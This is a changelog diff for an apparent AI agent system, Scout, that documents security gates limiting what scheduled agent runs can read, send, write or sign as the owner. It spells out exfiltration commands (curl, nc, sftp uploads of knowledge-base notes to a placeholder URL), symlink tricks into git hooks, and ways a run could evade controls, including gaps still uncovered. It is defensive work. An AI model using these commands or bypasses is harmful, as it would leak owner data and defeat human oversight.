+    syntax alone (`nullglob`, `nomatch`, `errexit`, `pipefail`…), or passes an argument that isn't a literal flag or
+    name (`set $x`, `set "$@"`);
+  - the command word is an expansion (`$c -4`, `` `echo set` -4 ``), or the command is `emulate`, `eval`, `source`, `.`, `alias` or
+    `autoload`;
+  - it starts a shell that reads its commands from stdin or a script (`… | zsh`, `zsh <<< …`), a shell with an
+    unusual flag, or any ksh;
+  - it sets `options`, `GLOBIGNORE`, `BASHOPTS`, `SHELLOPTS`, `BASH_ENV`, `ENV`, `ZDOTDIR` or `fpath`, also with
+    `read`, `printf -v`, `export` or a `for` loop, defines a function or alias by assignment
+    (`functions[f]='set -4'`), or names `.zshenv`;
+  - a parameter expansion assigns (`echo "${options[globdots]::=on}"`), or a glob qualifier has `D`;
+  - a program the gate doesn't know names a glob option in its arguments.
+  - Not counted: an option's name in the arguments of git, gh, grep, echo and similar programs is text, and so are
+    `~`, `#` and `^` under the run's own options. So `cat ~/.zshrc~`, `git commit -m "explain setopt"` and
+    `setopt nullglob` pass. A `[!]` that never closes is any one character, as zsh reads it.
+- **Tests for extracting into protected folders** (`engine/tests/unit/test_secret_glob_and_extract_gate.py`):
+  `tar -x -C` and `ditto` into Claude Code's settings folder, a repository's `.git/hooks`, the owner state folder
+  and each owner store, or a folder holding one, are denied by the copy and extract judging.
+- **A scheduled run can't send a raw KB note over the network.** The KB read gate didn't count curl as a reader of files, so `curl -d @knowledge-base/x.md URL`, `--data-binary @…`, `-F file=@…`, `-T …`, `curl file://…` and `curl -K …` were allowed and nothing was recorded (found by the security review of #824; the run sandbox allows outbound network). The gate now judges what these programs read, the way it judges a copy's sources:
+  - curl (and curlie): an `@file` value of `-d`/`--data*`, `--json` and `--url-query`; `-F name=@file`, `name=<file` and a part's `;headers=@file` (any case); `-T`/`--upload-file`; `file://` URLs (percent-decoded); `-K`/`--config`; `--variable name@file` and `%name@file`, and the `--expand-*` options built from variables, quoted or not, with their `:trim`, `:json`, `:url`, `:b64` and `:64dec` functions applied; `-H @file`, `-w @file`, `-b file`, `--netrc-file`, `--etag-compare` and `--url @file`. curl's own `{a,b}` and `[a-c]` globbing is spelled out first, so `fil{e}://…` and `x.m[d-d]` count, with or without `-g` (which ends at `--next`); a glob with more spellings than are judged reads every file under the folder written before it. Abbreviated long options (`--upload`, `--dat`) count.
+  - wget and wget2: `--post-file`, `--body-file`, `-i`/`--input-file`, `--load-cookies`, `--config`, and the same settings given with `-e`.
+  - HTTPie (`http`, `https`, `xh`, `xhs`): `@file`, `field@file`, `field=@file`, `field:=@file`, `Header:@file` and `param==@file`.
+  - gh: `gist create FILE`, `api --input FILE` and `-F`/`-f key=@FILE`, `release create|upload TAG FILE`, `-F`/`--body-file`/`--notes-file FILE` (`-FFILE` and `-cF FILE` too, after any switch: `pr review -c -F FILE`, `pr merge -m -F FILE`) on an issue, a pull request, a release or a variable, `pr create -T FILE`, `workflow run -F key=@FILE`, `ssh-key`/`gpg-key add FILE` and `codespace cp FILE remote:…`.
+  - `sftp -b FILE` and `-o ProxyCommand=…`; socat's `FILE:`/`OPEN:`/`GOPEN:`/`PIPE:`/`CREATE:` addresses and bare paths; the commands socat's `EXEC:`/`SYSTEM:`, ncat's `--exec`/`--sh-exec` (abbreviated too) and `nc`/`netcat -e`/`-c` run.
+  - `python -m http.server` (`-mhttp.server`, `-um http.server` too) from the vault, or with `-d knowledge-base`: it serves the KB.
+- **The same sends through another command are judged too:**
+  - a sender `find -exec` runs (`find docs -exec curl -d @knowledge-base/x.md URL \;`, `-exec sh -c 'curl …'`, `-exec env curl …`, `-exec timeout 5 curl …`);
+  - one whose file is in the command's own variable or array (`D=@knowledge-base/x.md; curl -d "$D" URL`, `args=(-d @…); curl "${args[@]}"`, `args+=(…)`);
+  - one `xargs` hands its file to (`echo knowledge-base/x.md | xargs -I% curl -T % URL`, `xargs -I{} sh -c 'curl -T {} URL'`);
+  - a curl config or an sftp session the command feeds on stdin (`curl -K - <<< 'upload-file = knowledge-base/x.md'`, `-K /dev/fd/0`, `{ echo …; } | curl -K -`, `curl -K <(echo …)`, `sftp host <<< 'put knowledge-base/x.md'`, `sftp host:folder <<< …`), following the session's `lcd` and reading `put -r` as a whole folder.
+- What the command doesn't show is recorded as `program_path` (denied once `DENY_UNRESOLVED_READS` is on): a curl or wget config file, a curl variable from a file or the environment, an sftp batch file, a config or a session from a pipe the gate can't read, a range with more paths than it judges, and a `CURL_HOME`, `WGETRC` or `HOME` the command sets for curl or wget.
+- A labelled read piped in (`scoutctl kb read … | curl -d @-`) is still allowed: stdin is not a file, and the outbound rules judge it. Stdin from a note (`nc host 80 < knowledge-base/x.md`) and scp/rsync sources were already denied.
+- Not judged: files a program reads but doesn't send (`--cert`, `--key`, `--cacert`, `--hsts`, `--alt-svc`, wget's certificate options), and aws, gsutil, mail, mutt, lftp, ftp, tftp and aria2c.
+- **No run or script can write the Lab's weights cache, and its fetch follows no link** (`engine/scout/lab/weights.py`, `engine/scout/kb/hook_paths.py`, `engine/scout/lab/sandbox.py`). `~/Library/Caches/Scout/lab-weights` (and the `Scout` folder's own name above it) is protected in both the hook layer and the run sandbox's kernel profile, and the experiment sandbox denies writes to the whole cache. The detached supervisor, which fetches unsandboxed as the owner, opens every folder from `Scout` down with `O_NOFOLLOW`, creates, renames and removes files relative to those folders, and checks that each folder resolves inside the cache: a symbolic link anywhere in the cache fails the fetch with an error naming it. Reading the cache stays allowed.
+- **The owner's Hugging Face login is one of Scout's secrets** (`engine/scout/kb/hook_paths.py`, `engine/scout/sandbox/profile.py`, `engine/scout/lab/sandbox.py`). `token` and `stored_tokens` in `~/.cache/huggingface` (and under `$XDG_CACHE_HOME`, `$HF_HOME`, and `$HF_TOKEN_PATH` when set) can't be read or written by a scheduled run, in the hook layer or the kernel profile, nor read by an experiment's script. The Lab's weights fetch still reads the token outside every run.
+- **A scheduled run never acts as the owner in the Lab** (`engine/scout/lab/cli.py`, `engine/scout/kb/live_run.py`). In a run, `scoutctl lab approve|reject|pause|resume|close|reopen|veto`, `lab experiment stop`, and `lab comment` by any author but `scout` are refused by the engine and denied by the run's Bash gate (for `lab comment`, unless every `--author` token, in either spelling, is exactly `scout`). A run relays an owner's inbox idea under Scout's own name, quoting it: `lab comment <slug> --author scout --relayed-from inbox.md --text '…'`. Only comments the owner writes outside runs (the app or the CLI) count as owner steering. `scout.lab.ops.comment`, `owner_verb`, `experiments.veto` and the owner's comment record refuse in a run themselves too, by `scout.sandbox.broker.scheduled_caller` (#837): not the environment alone, but also a sandboxed process, an unreadable process table, and a scheduled run's wrapper among the process's ancestors, so a run that scrubbed `SCOUT_MODE` inside python or started a child with an empty environment is still refused. A process a run detached from its wrapper and ran outside the run's sandbox gets past that check. A line a run writes into a thread file directly, attributed to the owner, is caught when it is read (next entry).
+- **Owner comments in the Lab are verified when they are read, and a forged one is plain text** (`engine/scout/lab/vouch.py`, `engine/scout/lab/summary.py`, `engine/scout/lab/ops.py`, `engine/scout/scripts/bootstrap_doctor.py`, `phases/research/research-targets.md`). `scoutctl lab comment` (and the app, through it) records a hash of each owner comment (thread, the question or experiment it sits under, author, stamp, text) in `lab-owner-acts.jsonl` in the run brokers' owner folder, which no run can write, before writing the comment. `lab show --json` and `lab list --json` mark every comment `verified`; one the record doesn't vouch for (hand-written, copied under another question, or edited) isn't owner steering: it doesn't count in `unanswered_comments`, can't stand in for the owner's comment when a run drops a question, and is listed apart (`unverified_comments`). The research brain acts on verified comments only, and `scoutctl doctor` warns about unverified ones. No file is changed. The record is per Mac, so owner comments written on another clone, or typed by hand in an editor, read as unverified here: post them again through the app or `scoutctl lab comment` and delete the hand-typed line. A record that isn't this user's own regular file, is writable by others, or is a hard link vouches for nothing (fail closed), and `scoutctl doctor` says so. Not covered: a comment the owner deleted (by hand, or with the KB browser's edit, delete or rename of a Lab page) can be pasted back by a run and reads as verified again, because no deletion goes through the engine to record it; and a new thread that reuses a deleted or renamed thread's slug reads the old rows as verified for the same comment lines.
+- **No run can plant the owner's state folder** (`engine/scout/kb/hook_paths.py`, `engine/scout/safe_write.py`, `engine/scout/lab/vouch.py`). `~/.local`, `~/.local/state` and `~/.local/state/scout` are each protected as their own name (no make, link, rename or removal of that name) in the hook layer and the run sandbox's kernel profile, under every home, so a run can't put a link where a missing one should be and take an owner store's next write. The Lab's comment record is reached through every folder from the account's home opened without following a link (`safe_write.nofollow_dir`): a link anywhere on the way makes a write refuse and a read verify nothing. With the run sandbox off (`SCOUT_RUN_SANDBOX=off`), the hook layer alone doesn't stop a Bash `mkdir`, `tar`, `ditto` or `rsync` from planting `~/.local`.
+- **The test suite's stand-in for the account's home is honoured only in the owner's processes** (`engine/scout/kb/hook_paths.py`, `engine/scout/sandbox/broker.py`). `SCOUT_TEST_ACCOUNT_HOME` was gated on the environment alone, so a run could start a child with `SCOUT_MODE` unset and the variable pointing at a folder of its own, and that child would read the Lab's comment record from there. It is now ignored, as the owner's writes are refused, in a sandboxed process, under a scheduled run's wrapper, or when the process table can't be read; the check runs once per process.
+- **A scheduled run can't write through a link it made earlier in the same command** (`engine/scout/kb/live_run.py`).
+  The run gate judged a write by its spelling and resolved only links already on disk, so a command that first
+  made a link and then copied or extracted through it wrote wherever the link pointed: `ln -s ~/code/repo /tmp/s
+  && tar -xf a.tar -C /tmp/s` into a repository's root, `ln -s repo/.git/hooks h && cp x h/pre-commit` into its
+  hooks (round-2 security review of #842). The links a command makes (`ln` and `gln`, symbolic or hard, `link`,
+  `cp -s` and `cp -l`) are now kept, and a later write, copy, extract, split or removal whose path crosses one is
+  judged at the link's target too, through chains of links of any length and `..`, with a symlink's relative
+  target read from its own folder. A link made through or inside an earlier one is kept where that one points,
+  and a copy or move (`cp -R|-a|-P`, `mv`, `rsync -a`, `ditto`) takes along the links it carries, made in the
+  command or already on disk. A link and a later path match however each is spelled: from the session's folder or
+  absolute, with the variables and defaults the gate's own judge fills in (`${x:-h}`), in any letter case, with
+  `..` through a folder the command made, or through a folder already on disk under another name (`/tmp` is
+  `/private/tmp`); a glob or brace that may name a made link, resolved or as spelled (`/t?p/x`), is refused, and a
+  quoted name (`"b (copy)"`) is read literally. A command that makes a link, or extracts, is walked a second time,
+  so a write before the link in a loop's text is judged through it too. A write inside a folder the command
+  unpacked an archive into (`tar`, `unzip`, `7z`, `cpio`, `pax`, `scp`, `ditto -x`, `hdiutil attach`, `rsync` from another host), earlier in
+  the command, or anywhere in one whose parts may run again or at once (a loop, a trap, a later part of a
+  pipeline, a process substitution, `eval`, `xargs`, `find -exec`), is refused with its own reason, since what lands there, links
+  included, can't be known; removing or moving a file the archive left directly in that folder still passes. A
+  destination with a trailing slash (`ln -sfn x h/`) is followed even with `-n`, as BSD `ln` does. The command after
+  a `|&` is judged too: the gate read its first word as `&` and skipped it, before this change as well.
+  Refused as well: a write through a link whose target the gate can't work out (`ln -s "$(pwd)" s`), and a command
+  that makes more than 64 links, whose paths lead to more than 256 places, whose link matching runs past 250,000
+  comparisons, or whose copies would read more than 4,096 entries looking for links (each folder on disk read once,
+  however it is spelled; past that, what they copy is unknown): a link pointing inside itself, a loop of `ln` or
+  `cp -R` over hundreds of values, or copies of a node_modules-sized folder held the hook past its timeout
+  (security review of #856). Removing or renaming the link itself (`rm s`, `mv s t`) isn't judged at its target.
+  Not covered: links made by an inline program (`python3 -c 'os.symlink(…)'`, `perl`, `ruby`) or zsh's `zf_ln`,
+  `rename`, and an `ln`, extract or write behind a launcher (`env`, `timeout`, `xargs … sh -c`, `find -exec sh
+  -c`), whose command the gate doesn't walk until the launcher unwrapping in #855 lands.
 
 ## [0.18.26] - 2026-11-30
 
